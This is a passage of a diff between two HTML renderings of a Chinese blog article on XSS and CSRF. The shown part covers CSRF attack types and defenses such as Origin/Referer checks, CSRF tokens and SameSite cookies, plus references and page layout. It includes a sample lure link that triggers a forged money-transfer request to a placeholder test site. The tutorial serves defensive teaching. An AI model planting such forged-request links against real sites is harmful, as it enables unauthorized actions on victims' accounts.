class="tag">&lt;/<span class="name">script</span>&gt;</span></span><br></pre></td></tr></table></figure></div>
 <p>访问该页面后，表单会自动提交，相当于模拟用户完成了一次 POST 操作。</p>
 <ul>
 <li>相比 GET 类型，POST 类型通常需要构造一个表单并执行 JS 自动提交。</li>
 </ul>
 <h3 id="3-3-链接类型"><a href="#3-3-链接类型" class="headerlink" title="3.3 链接类型"></a>3.3 链接类型</h3><p>链接类型的 CSRF 并不常见，比起其他两种用户打开页面就中招的情况，这种需要用户点击链接才会触发。</p>
 <p><strong>攻击场景：</strong><br>攻击者通常会以比较夸张的词语诱骗用户点击，例如：</p>
-<figure class="highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><code class="hljs html"><span class="hljs-tag">&lt;<span class="hljs-name">a</span> <span class="hljs-attr">href</span>=<span class="hljs-string">&quot;http://test.com/csrf/transfer.php?amount=1000&amp;for=hacker&quot;</span> <span class="hljs-attr">taget</span>=<span class="hljs-string">&quot;_blank&quot;</span>&gt;</span><br>  重磅消息！！<br><span class="hljs-tag">&lt;/<span class="hljs-name">a</span>&gt;</span><br></code></pre></td></tr></table></figure>
+<div class="code-container" data-rel="Html"><figure class="iseeu highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="tag">&lt;<span class="name">a</span> <span class="attr">href</span>=<span class="string">&quot;http://test.com/csrf/transfer.php?amount=1000&amp;for=hacker&quot;</span> <span class="attr">taget</span>=<span class="string">&quot;_blank&quot;</span>&gt;</span></span><br><span class="line">  重磅消息！！</span><br><span class="line"><span class="tag">&lt;/<span class="name">a</span>&gt;</span></span><br></pre></td></tr></table></figure></div>
 
 <ul>
 <li>需要用户主动点击，成功率相对较低。</li>
@@ -469,7 +840,7 @@
 <li>Origin Header</li>
 </ul>
 <p>在部分与CSRF有关的请求中，请求的Header中会携带Origin字段。字段内包含请求的域名（不包含path及query）。如果Origin存在，那么直接使用Origin中的字段确认来源域名就可以。</p>
-<p>在以下两种情况下<code>Origin</code>并不存在：<br>    1. <strong>IE11同源策略：</strong> IE 11 不会在跨站CORS请求上添加Origin标头，Referer头将仍然是唯一的标识。最根本原因是因为IE 11对同源的定义和其他浏览器有不同，有两个主要的区别，可以参考<a target="_blank" rel="noopener" href="https://developer.mozilla.org/en-US/docs/Web/Security/Same-origin_policy#IE_Exceptions">MDN Same-origin_policy#IE_Exceptions</a><br>    2. <strong>302重定向：</strong> 在302重定向之后Origin不包含在重定向的请求中，因为Origin可能会被认为是其他来源的敏感信息。对于302重定向的情况来说都是定向到新的服务器上的URL，因此浏览器不想将Origin泄漏到新的服务器上。</p>
+<p>在以下两种情况下<code>Origin</code>并不存在：<br>    1. <strong>IE11同源策略：</strong> IE 11 不会在跨站CORS请求上添加Origin标头，Referer头将仍然是唯一的标识。最根本原因是因为IE 11对同源的定义和其他浏览器有不同，有两个主要的区别，可以参考<a class="link"   target="_blank" rel="noopener" href="https://developer.mozilla.org/en-US/docs/Web/Security/Same-origin_policy#IE_Exceptions" >MDN Same-origin_policy#IE_Exceptions<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a><br>    2. <strong>302重定向：</strong> 在302重定向之后Origin不包含在重定向的请求中，因为Origin可能会被认为是其他来源的敏感信息。对于302重定向的情况来说都是定向到新的服务器上的URL，因此浏览器不想将Origin泄漏到新的服务器上。</p>
 <ul>
 <li>Referer Header</li>
 </ul>
@@ -582,9 +953,9 @@
 <li>服务器验证请求中的 Token 是否与 Session 中的 Token 一致。</li>
 </ol>
 <p><strong>防御实现：</strong><br>前端：</p>
-<figure class="highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><code class="hljs html"><span class="hljs-tag">&lt;<span class="hljs-name">form</span> <span class="hljs-attr">action</span>=<span class="hljs-string">&quot;/transfer&quot;</span> <span class="hljs-attr">method</span>=<span class="hljs-string">&quot;POST&quot;</span>&gt;</span><br>    <span class="hljs-tag">&lt;<span class="hljs-name">input</span> <span class="hljs-attr">type</span>=<span class="hljs-string">&quot;hidden&quot;</span> <span class="hljs-attr">name</span>=<span class="hljs-string">&quot;csrf_token&quot;</span> <span class="hljs-attr">value</span>=<span class="hljs-string">&quot;jv93-d93a-32fa-1123&quot;</span> /&gt;</span><br>    ...<br><span class="hljs-tag">&lt;/<span class="hljs-name">form</span>&gt;</span><br></code></pre></td></tr></table></figure>
+<div class="code-container" data-rel="Html"><figure class="iseeu highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="tag">&lt;<span class="name">form</span> <span class="attr">action</span>=<span class="string">&quot;/transfer&quot;</span> <span class="attr">method</span>=<span class="string">&quot;POST&quot;</span>&gt;</span></span><br><span class="line">    <span class="tag">&lt;<span class="name">input</span> <span class="attr">type</span>=<span class="string">&quot;hidden&quot;</span> <span class="attr">name</span>=<span class="string">&quot;csrf_token&quot;</span> <span class="attr">value</span>=<span class="string">&quot;jv93-d93a-32fa-1123&quot;</span> /&gt;</span></span><br><span class="line">    ...</span><br><span class="line"><span class="tag">&lt;/<span class="name">form</span>&gt;</span></span><br></pre></td></tr></table></figure></div>
 <p>后端：</p>
-<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><code class="hljs python"><span class="hljs-keyword">if</span> request.form[<span class="hljs-string">&#x27;csrf_token&#x27;</span>] == session[<span class="hljs-string">&#x27;csrf_token&#x27;</span>]:<br>    <span class="hljs-comment"># Token 匹配，执行操作</span><br><span class="hljs-keyword">else</span>:<br>    <span class="hljs-comment"># Token 不匹配，拒绝</span><br></code></pre></td></tr></table></figure>
+<div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">if</span> request.form[<span class="string">&#x27;csrf_token&#x27;</span>] == session[<span class="string">&#x27;csrf_token&#x27;</span>]:</span><br><span class="line">    <span class="comment"># Token 匹配，执行操作</span></span><br><span class="line"><span class="keyword">else</span>:</span><br><span class="line">    <span class="comment"># Token 不匹配，拒绝</span></span><br></pre></td></tr></table></figure></div>
 
 <p>这种防御方案需要确保当前网站中不存在XSS漏洞，如果存在XSS漏洞，攻击者则能够通过XSS漏洞获取得到token，从而进一步实现CSRF漏洞。</p>
 <p>在分布式环境下，由于请求可能会被负载均衡器分发到不同的服务器（节点 A 生成了 Token，但请求被转发到了节点 B），传统的“将 Token 存在本地 Session 内存中”的方案会失效。</p>
@@ -615,7 +986,7 @@
 </ol>
 <h3 id="4-4-Samesite-Cookie-属性"><a href="#4-4-Samesite-Cookie-属性" class="headerlink" title="4.4 Samesite Cookie 属性"></a>4.4 Samesite Cookie 属性</h3><p>Google 起草了一份草案来改进 HTTP 协议，那就是为 Set-Cookie 响应头新增 Samesite 属性，它用来标明这个 Cookie 是个“同站 Cookie”，同站 Cookie 只能作为第一方 Cookie，不能作为第三方 Cookie。</p>
 <p><strong>配置示例：</strong></p>
-<figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs http"><span class="hljs-attribute">Set-Cookie</span><span class="hljs-punctuation">: </span>session_id=xyz123; SameSite=Strict;<br></code></pre></td></tr></table></figure>
+<div class="code-container" data-rel="Http"><figure class="iseeu highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="attribute">Set-Cookie</span><span class="punctuation">: </span>session_id=xyz123; SameSite=Strict;</span><br></pre></td></tr></table></figure></div>
 
 <p><strong>属性值：</strong></p>
 <ul>
@@ -658,391 +1029,416 @@
 <li><strong>前后端分离</strong>：JWT 等认证方式（Header 携带 Token）天然免疫 CSRF（前提是不把 Token 存 Cookie 或 Cookie 设置了 HttpOnly&#x2F;SameSite）。</li>
 </ol>
 <h1 id="参考链接"><a href="#参考链接" class="headerlink" title="参考链接"></a>参考链接</h1><ol>
-<li><a target="_blank" rel="noopener" href="https://tech.meituan.com/2018/09/27/fe-security.html">https://tech.meituan.com/2018/09/27/fe-security.html</a></li>
-<li><a target="_blank" rel="noopener" href="https://tech.meituan.com/2018/10/11/fe-security-csrf.html">https://tech.meituan.com/2018/10/11/fe-security-csrf.html</a></li>
-<li><a target="_blank" rel="noopener" href="https://alf.nu/">https://alf.nu/</a></li>
-<li><a target="_blank" rel="noopener" href="https://geeeez.github.io/posts/xss%E4%B9%8BCSP%E7%9A%84%E5%8E%9F%E7%90%86%E5%92%8C%E7%BB%95%E8%BF%87/">https://geeeez.github.io/posts/xss%E4%B9%8BCSP%E7%9A%84%E5%8E%9F%E7%90%86%E5%92%8C%E7%BB%95%E8%BF%87/</a></li>
-<li><a target="_blank" rel="noopener" href="https://www.freebuf.com/articles/web/333173.html">https://www.freebuf.com/articles/web/333173.html</a></li>
-<li><a target="_blank" rel="noopener" href="https://cheatsheetseries.owasp.org/cheatsheets/Cross-Site_Request_Forgery_Prevention_Cheat_Sheet.html">https://cheatsheetseries.owasp.org/cheatsheets/Cross-Site_Request_Forgery_Prevention_Cheat_Sheet.html</a></li>
-<li><a target="_blank" rel="noopener" href="https://portswigger.net/web-security/csrf/bypassing-samesite-restrictions">https://portswigger.net/web-security/csrf/bypassing-samesite-restrictions</a></li>
-<li><a target="_blank" rel="noopener" href="https://words.filippo.io/csrf/">https://words.filippo.io/csrf/</a></li>
-<li><a target="_blank" rel="noopener" href="https://ghostsecurity.com/blog/csrf-in-2025-not-dead-just-different">https://ghostsecurity.com/blog/csrf-in-2025-not-dead-just-different</a></li>
+<li><a class="link"   target="_blank" rel="noopener" href="https://tech.meituan.com/2018/09/27/fe-security.html" >https://tech.meituan.com/2018/09/27/fe-security.html<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a></li>
+<li><a class="link"   target="_blank" rel="noopener" href="https://tech.meituan.com/2018/10/11/fe-security-csrf.html" >https://tech.meituan.com/2018/10/11/fe-security-csrf.html<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a></li>
+<li><a class="link"   target="_blank" rel="noopener" href="https://alf.nu/" >https://alf.nu/<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a></li>
+<li><a class="link"   target="_blank" rel="noopener" href="https://geeeez.github.io/posts/xss%E4%B9%8BCSP%E7%9A%84%E5%8E%9F%E7%90%86%E5%92%8C%E7%BB%95%E8%BF%87/" >https://geeeez.github.io/posts/xss%E4%B9%8BCSP%E7%9A%84%E5%8E%9F%E7%90%86%E5%92%8C%E7%BB%95%E8%BF%87/<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a></li>
+<li><a class="link"   target="_blank" rel="noopener" href="https://www.freebuf.com/articles/web/333173.html" >https://www.freebuf.com/articles/web/333173.html<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a></li>
+<li><a class="link"   target="_blank" rel="noopener" href="https://cheatsheetseries.owasp.org/cheatsheets/Cross-Site_Request_Forgery_Prevention_Cheat_Sheet.html" >https://cheatsheetseries.owasp.org/cheatsheets/Cross-Site_Request_Forgery_Prevention_Cheat_Sheet.html<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a></li>
+<li><a class="link"   target="_blank" rel="noopener" href="https://portswigger.net/web-security/csrf/bypassing-samesite-restrictions" >https://portswigger.net/web-security/csrf/bypassing-samesite-restrictions<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a></li>
+<li><a class="link"   target="_blank" rel="noopener" href="https://words.filippo.io/csrf/" >https://words.filippo.io/csrf/<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a></li>
+<li><a class="link"   target="_blank" rel="noopener" href="https://ghostsecurity.com/blog/csrf-in-2025-not-dead-just-different" >https://ghostsecurity.com/blog/csrf-in-2025-not-dead-just-different<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a></li>
 </ol>
 
-                
-              </div>
-            
-            <hr/>
-            <div>
-              <div class="post-metas my-3">
-  
-    <div class="post-meta mr-3 d-flex align-items-center">
-      <i class="iconfont icon-category"></i>
-      
+		</div>
 
-<span class="category-chains">
-  
-  
-    
-      <span class="category-chain">
+		
+		<div class="post-copyright-info w-full my-8 px-2 sm:px-6 md:px-8">
+			<div class="article-copyright-info-container">
+    <ul>
+        <li><strong>标题:</strong> 深入研究前端漏洞安全（XSS、CSRF）</li>
+        <li><strong>作者:</strong> coojoo</li>
+        <li><strong>创建于
+                :</strong> 2025-12-24 21:47:36</li>
         
-  <a href="/categories/%E6%94%BB%E9%98%B2%E6%B8%97%E9%80%8F/" class="category-chain-item">攻防渗透</a>
-  
-  
+            <li>
+                <strong>更新于
+                    :</strong> 2026-04-27 14:33:12
+            </li>
+        
+        <li>
+            <strong>链接:</strong> https://coojoo.cn/2025/12/24/深入研究前端漏洞安全（XSS、CSRF）/
+        </li>
+        <li>
+            <strong>
+                版权声明:
+            </strong>
+            
 
-      </span>
-    
-  
-</span>
-
-    </div>
-  
-  
-    <div class="post-meta">
-      <i class="iconfont icon-tags"></i>
-      
-        <a href="/tags/%E6%94%BB%E9%98%B2%E6%B8%97%E9%80%8F/" class="print-no-link">#攻防渗透</a>
-      
-        <a href="/tags/XSS/" class="print-no-link">#XSS</a>
-      
-        <a href="/tags/CSRF/" class="print-no-link">#CSRF</a>
-      
-        <a href="/tags/%E5%89%8D%E7%AB%AF%E5%AE%89%E5%85%A8/" class="print-no-link">#前端安全</a>
-      
-    </div>
-  
+            
+                本文章采用 <a class="license" target="_blank" rel="noopener" href="https://creativecommons.org/licenses/by/4.0">CC BY 4.0</a> 进行许可。
+            
+        </li>
+    </ul>
 </div>
 
+		</div>
+		
 
-              
-  
+		
+		<ul class="post-tags-box text-lg mt-1.5 flex-wrap justify-center flex md:hidden">
+			
+			<li class="tag-item mx-0.5">
+				<a href="/tags/%E6%94%BB%E9%98%B2%E6%B8%97%E9%80%8F/">#攻防渗透</a>&nbsp;
+			</li>
+			
+			<li class="tag-item mx-0.5">
+				<a href="/tags/XSS/">#XSS</a>&nbsp;
+			</li>
+			
+			<li class="tag-item mx-0.5">
+				<a href="/tags/CSRF/">#CSRF</a>&nbsp;
+			</li>
+			
+			<li class="tag-item mx-0.5">
+				<a href="/tags/%E5%89%8D%E7%AB%AF%E5%AE%89%E5%85%A8/">#前端安全</a>&nbsp;
+			</li>
+			
+		</ul>
+		
 
-  <div class="license-box my-3">
-    <div class="license-title">
-      <div>深入研究前端漏洞安全（XSS、CSRF）</div>
-      <div>https://coojoo.cn/2025/12/24/深入研究前端漏洞安全（XSS、CSRF）/</div>
-    </div>
-    <div class="license-meta">
-      
-        <div class="license-meta-item">
-          <div>作者</div>
-          <div>Candy</div>
-        </div>
-      
-      
-        <div class="license-meta-item license-meta-date">
-          <div>发布于</div>
-          <div>2025年12月24日</div>
-        </div>
-      
-      
-        <div class="license-meta-item license-meta-date">
-          <div>更新于</div>
-          <div>2026年4月27日</div>
-        </div>
-      
-      
-        <div class="license-meta-item">
-          <div>许可协议</div>
-          <div>
+		
+
+		
+		<div class="article-nav my-8 flex justify-between items-center px-2 sm:px-6 md:px-8">
+			
+			<div class="article-prev border-border-color shadow-redefine-flat shadow-shadow-color-2 rounded-medium px-4 py-2 hover:shadow-redefine-flat-hover hover:shadow-shadow-color-2">
+				<a class="prev" rel="prev" href="/2026/04/27/%E5%90%91%E9%87%8F%E6%95%B0%E6%8D%AE%E5%BA%93%E5%92%8CRAG%E7%9F%A5%E8%AF%86%E5%BA%93%E4%BC%98%E5%8C%96%E7%AD%96%E7%95%A5/">
+					<span class="left arrow-icon flex justify-center items-center">
+						<i class="fa-solid fa-chevron-left"></i>
+					</span>
+					<span class="title flex justify-center items-center">
+						<span class="post-nav-title-item truncate max-w-48">向量数据库和RAG知识库优化策略</span>
+						<span class="post-nav-item">上一篇</span>
+					</span>
+				</a>
+			</div>
+			
+			
+			<div class="article-next border-border-color shadow-redefine-flat shadow-shadow-color-2 rounded-medium px-4 py-2 hover:shadow-redefine-flat-hover hover:shadow-shadow-color-2">
+				<a class="next" rel="next" href="/2025/12/20/%E5%8F%8D%E5%B0%84DLL%E6%B3%A8%E5%85%A5-Reflective-DLL-Injection/">
+					<span class="title flex justify-center items-center">
+						<span class="post-nav-title-item truncate max-w-48">反射DLL注入 (Reflective DLL Injection)</span>
+						<span class="post-nav-item">下一篇</span>
+					</span>
+					<span class="right arrow-icon flex justify-center items-center">
+						<i class="fa-solid fa-chevron-right"></i>
+					</span>
+				</a>
+			</div>
+			
+		</div>
+		
+
+
+		
+	</div>
+
+	
+	<div class="toc-content-container">
+		<div class="post-toc-wrap">
+	<div class="post-toc">
+		<div class="toc-title">目录</div>
+		<div class="page-title">深入研究前端漏洞安全（XSS、CSRF）</div>
+		<ol class="nav"><li class="nav-item nav-level-1"><a class="nav-link" href="#%E5%89%8D%E8%A8%80"><span class="nav-text">前言</span></a></li><li class="nav-item nav-level-1"><a class="nav-link" href="#%E8%B7%A8%E7%AB%99%E8%84%9A%E6%9C%AC%E6%94%BB%E5%87%BB%EF%BC%88XSS-Cross-Site-Scripting%EF%BC%89"><span class="nav-text">跨站脚本攻击（XSS, Cross-Site Scripting）</span></a><ol class="nav-child"><li class="nav-item nav-level-2"><a class="nav-link" href="#1-%E5%9F%BA%E7%A1%80%E6%A6%82%E5%BF%B5"><span class="nav-text">1. 基础概念</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#2-XSS-%E6%BC%8F%E6%B4%9E%E5%88%86%E7%B1%BB"><span class="nav-text">2. XSS 漏洞分类</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#2-1-%E5%8F%8D%E5%B0%84%E5%9E%8B-XSS"><span class="nav-text">2.1 反射型 XSS</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#2-2-%E5%AD%98%E5%82%A8%E5%9E%8B-XSS"><span class="nav-text">2.2 存储型 XSS</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#2-3-DOM-%E5%9E%8B-XSS"><span class="nav-text">2.3 DOM 型 XSS</span></a></li></ol></li><li class="nav-item nav-level-2"><a class="nav-link" href="#3-XSS-%E9%98%B2%E5%BE%A1%E6%96%B9%E6%A1%88"><span class="nav-text">3. XSS 防御方案</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#3-1-%E8%BE%93%E5%85%A5%E9%AA%8C%E8%AF%81%E4%B8%8E%E8%BF%87%E6%BB%A4"><span class="nav-text">3.1 输入验证与过滤</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#3-2-%E8%BE%93%E5%87%BA%E7%BC%96%E7%A0%81%EF%BC%88%E8%BD%AC%E4%B9%89%EF%BC%89"><span class="nav-text">3.2 输出编码（转义）</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#3-3-%E5%86%85%E5%AE%B9%E5%AE%89%E5%85%A8%E7%AD%96%E7%95%A5%EF%BC%88CSP%EF%BC%89"><span class="nav-text">3.3 内容安全策略（CSP）</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#3-4-HttpOnly-Cookie"><span class="nav-text">3.4 HttpOnly Cookie</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#3-5-%E9%81%BF%E5%85%8D%E5%8D%B1%E9%99%A9-API"><span class="nav-text">3.5 避免危险 API</span></a></li></ol></li><li class="nav-item nav-level-2"><a class="nav-link" href="#4-XSS-%E6%94%BB%E5%87%BB-bypass"><span class="nav-text">4. XSS 攻击 bypass</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#4-1-JSONP%E5%8A%AB%E6%8C%81-bypass-CSP"><span class="nav-text">4.1 JSONP劫持 bypass CSP</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#4-2-%E5%88%A9%E7%94%A8%E8%A7%A3%E6%9E%90%E5%99%A8%E5%AE%B9%E9%94%99-bypass-WAF"><span class="nav-text">4.2 利用解析器容错 bypass WAF</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#4-3-Base-URI%E5%8A%AB%E6%8C%81-bypass-CSP"><span class="nav-text">4.3 Base-URI劫持 bypass CSP</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#4-4-%E5%88%A9%E7%94%A8-CDN-%E7%9A%84%E9%9D%99%E6%80%81%E8%B5%84%E6%BA%90-Static-Bypass"><span class="nav-text">4.4 利用 CDN 的静态资源 (Static Bypass)</span></a></li></ol></li><li class="nav-item nav-level-2"><a class="nav-link" href="#5-%E6%80%BB%E7%BB%93"><span class="nav-text">5. 总结</span></a></li></ol></li><li class="nav-item nav-level-1"><a class="nav-link" href="#%E8%B7%A8%E7%AB%99%E8%AF%B7%E6%B1%82%E4%BC%AA%E9%80%A0%E6%BC%8F%E6%B4%9E%EF%BC%88CSRF-Cross-Site-Request-Forgery%EF%BC%89"><span class="nav-text">跨站请求伪造漏洞（CSRF, Cross-Site Request Forgery）</span></a><ol class="nav-child"><li class="nav-item nav-level-2"><a class="nav-link" href="#1-%E5%9F%BA%E7%A1%80%E6%A6%82%E5%BF%B5-1"><span class="nav-text">1. 基础概念</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#2-%E6%94%BB%E5%87%BB%E5%8E%9F%E7%90%86%E4%B8%8E%E6%B5%81%E7%A8%8B"><span class="nav-text">2. 攻击原理与流程</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#3-CSRF-%E6%BC%8F%E6%B4%9E%E5%88%86%E7%B1%BB"><span class="nav-text">3. CSRF 漏洞分类</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#3-1-GET-%E7%B1%BB%E5%9E%8B"><span class="nav-text">3.1 GET 类型</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#3-2-POST-%E7%B1%BB%E5%9E%8B"><span class="nav-text">3.2 POST 类型</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#3-3-%E9%93%BE%E6%8E%A5%E7%B1%BB%E5%9E%8B"><span class="nav-text">3.3 链接类型</span></a></li></ol></li><li class="nav-item nav-level-2"><a class="nav-link" href="#4-CSRF-%E9%98%B2%E5%BE%A1%E6%96%B9%E6%A1%88"><span class="nav-text">4. CSRF 防御方案</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#4-1-%E5%90%8C%E6%BA%90%E6%A3%80%E6%B5%8B-Origin-%E5%92%8C-Referer"><span class="nav-text">4.1 同源检测 (Origin 和 Referer)</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#4-2-CSRF-Token"><span class="nav-text">4.2 CSRF Token</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#4-3-%E5%8F%8C%E9%87%8D-Cookie-%E9%AA%8C%E8%AF%81"><span class="nav-text">4.3 双重 Cookie 验证</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#4-4-Samesite-Cookie-%E5%B1%9E%E6%80%A7"><span class="nav-text">4.4 Samesite Cookie 属性</span></a></li></ol></li><li class="nav-item nav-level-2"><a class="nav-link" href="#5-%E6%80%BB%E7%BB%93-1"><span class="nav-text">5. 总结</span></a></li></ol></li><li class="nav-item nav-level-1"><a class="nav-link" href="#%E5%8F%82%E8%80%83%E9%93%BE%E6%8E%A5"><span class="nav-text">参考链接</span></a></li></ol>
+
+	</div>
+</div>
+	</div>
+	
+</div>
+
+			</div>
+
+			
+		</div>
+
+		<div class="main-content-footer">
+			<footer class="footer mt-5 py-5 h-auto text-base text-third-text-color relative border-t-2 border-t-border-color">
+    <div class="info-container py-3 text-center">
+        
+        <div class="text-center">
+            &copy;
             
-              
-              
-                <a class="print-no-link" target="_blank" href="https://creativecommons.org/licenses/by/4.0/">
-                  <span class="hint--top hint--rounded" aria-label="BY - 署名">
-                    <i class="iconfont icon-cc-by"></i>
-                  </span>
-                </a>
-              
+              <span>2024</span>
+              -
             
-          </div>
+            2026&nbsp;&nbsp;<i class="fa-solid fa-heart fa-beat" style="--fa-animation-duration: 0.8s; color: #ef4444"></i>&nbsp;&nbsp;<a href="/">coojoo</a>
+            
+                
+                <p class="post-count space-x-0.5">
+                    <span>
+                        共撰写了 83 篇文章
+                    </span>
+                    
+                        <span>
+                            共 226.4k 字
+                        </span>
+                    
+                </p>
+            
         </div>
-      
-    </div>
-    <div class="license-icon iconfont"></div>
-  </div>
-
-
-
-              
-                <div class="post-prevnext my-3">
-                  <article class="post-prev col-6">
-                    
-                    
-                      <a href="/2026/04/27/%E5%90%91%E9%87%8F%E6%95%B0%E6%8D%AE%E5%BA%93%E5%92%8CRAG%E7%9F%A5%E8%AF%86%E5%BA%93%E4%BC%98%E5%8C%96%E7%AD%96%E7%95%A5/" title="向量数据库和RAG知识库优化策略">
-                        <i class="iconfont icon-arrowleft"></i>
-                        <span class="hidden-mobile">向量数据库和RAG知识库优化策略</span>
-                        <span class="visible-mobile">上一篇</span>
-                      </a>
-                    
-                  </article>
-                  <article class="post-next col-6">
-                    
-                    
-                      <a href="/2025/12/20/%E5%8F%8D%E5%B0%84DLL%E6%B3%A8%E5%85%A5-Reflective-DLL-Injection/" title="反射DLL注入 (Reflective DLL Injection)">
-                        <span class="hidden-mobile">反射DLL注入 (Reflective DLL Injection)</span>
-                        <span class="visible-mobile">下一篇</span>
-                        <i class="iconfont icon-arrowright"></i>
-                      </a>
-                    
-                  </article>
-                </div>
-              
+        
+            <script data-swup-reload-script src="https://cn.vercount.one/js"></script>
+            <div class="relative text-center lg:absolute lg:right-[20px] lg:top-1/2 lg:-translate-y-1/2 lg:text-right">
+                
+                    <span id="busuanzi_container_site_uv" class="lg:!block">
+                        <span class="text-sm">访问人数</span>
+                        <span id="busuanzi_value_site_uv"></span>
+                    </span>
+                
+                
+                    <span id="busuanzi_container_site_pv" class="lg:!block">
+                        <span class="text-sm">总访问量</span>
+                        <span id="busuanzi_value_site_pv"></span>
+                    </span>
+                
             </div>
-
+        
+        <div class="relative text-center lg:absolute lg:left-[20px] lg:top-1/2 lg:-translate-y-1/2 lg:text-left">
+            <span class="lg:block text-sm">由 <?xml version="1.0" encoding="utf-8"?><!DOCTYPE svg PUBLIC "-//W3C//DTD SVG 1.1//EN" "http://www.w3.org/Graphics/SVG/1.1/DTD/svg11.dtd"><svg class="relative top-[2px] inline-block align-baseline" version="1.1" id="圖層_1" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" x="0px" y="0px" width="1rem" height="1rem" viewBox="0 0 512 512" enable-background="new 0 0 512 512" xml:space="preserve"><path fill="#0E83CD" d="M256.4,25.8l-200,115.5L56,371.5l199.6,114.7l200-115.5l0.4-230.2L256.4,25.8z M349,354.6l-18.4,10.7l-18.6-11V275H200v79.6l-18.4,10.7l-18.6-11v-197l18.5-10.6l18.5,10.8V237h112v-79.6l18.5-10.6l18.5,10.8V354.6z"/></svg><a target="_blank" class="text-base" href="https://hexo.io">Hexo</a> 驱动</span>
+            <span class="text-sm lg:block">主题&nbsp;<a class="text-base" target="_blank" href="https://github.com/EvanNotFound/hexo-theme-redefine">Redefine v2.9.0</a></span>
+        </div>
+        
+        
+            <div>
+                博客已运行 <span class="odometer" id="runtime_days" ></span> 天 <span class="odometer" id="runtime_hours"></span> 小时 <span class="odometer" id="runtime_minutes"></span> 分钟 <span class="odometer" id="runtime_seconds"></span> 秒
+            </div>
+        
+        
+            <script data-swup-reload-script>
+                try {
+                    function odometer_init() {
+                    const elements = document.querySelectorAll('.odometer');
+                    elements.forEach(el => {
+                        new Odometer({
+                            el,
+                            format: '( ddd).dd',
+                            duration: 200
+                        });
+                    });
+                    }
+                    odometer_init();
+                } catch (error) {}
+            </script>
+        
+        
             
-          </article>
-        </div>
-      </div>
-    </div>
+                
+        
+                
+        
+                
 
-    <div class="side-col d-none d-lg-block col-lg-2">
-      
-  <aside class="sidebar" style="margin-left: -1rem">
-    <div id="toc">
-  <p class="toc-header">
-    <i class="iconfont icon-list"></i>
-    <span>目录</span>
-  </p>
-  <div class="toc-body" id="toc-body"></div>
+                    
+                        <script data-swup-reload-script src="/js/mathjax-loader.js"></script>
+                    
+        
+        
+    </div>  
+</footer>
+		</div>
+	</div>
+
+	
+	<div class="post-tools">
+		<div class="post-tools-container">
+	<ul class="article-tools-list">
+		<!-- TOC aside toggle -->
+		
+		<li class="right-bottom-tools page-aside-toggle">
+			<i class="fa-regular fa-outdent"></i>
+		</li>
+		
+
+		<!-- go comment -->
+		
+	</ul>
+</div>
+	</div>
+	
+
+	<div class="right-side-tools-container">
+		<div class="side-tools-container">
+	<ul class="hidden-tools-list">
+		<li class="right-bottom-tools tool-font-adjust-plus flex justify-center items-center">
+			<i class="fa-regular fa-magnifying-glass-plus"></i>
+		</li>
+
+		<li class="right-bottom-tools tool-font-adjust-minus flex justify-center items-center">
+			<i class="fa-regular fa-magnifying-glass-minus"></i>
+		</li>
+
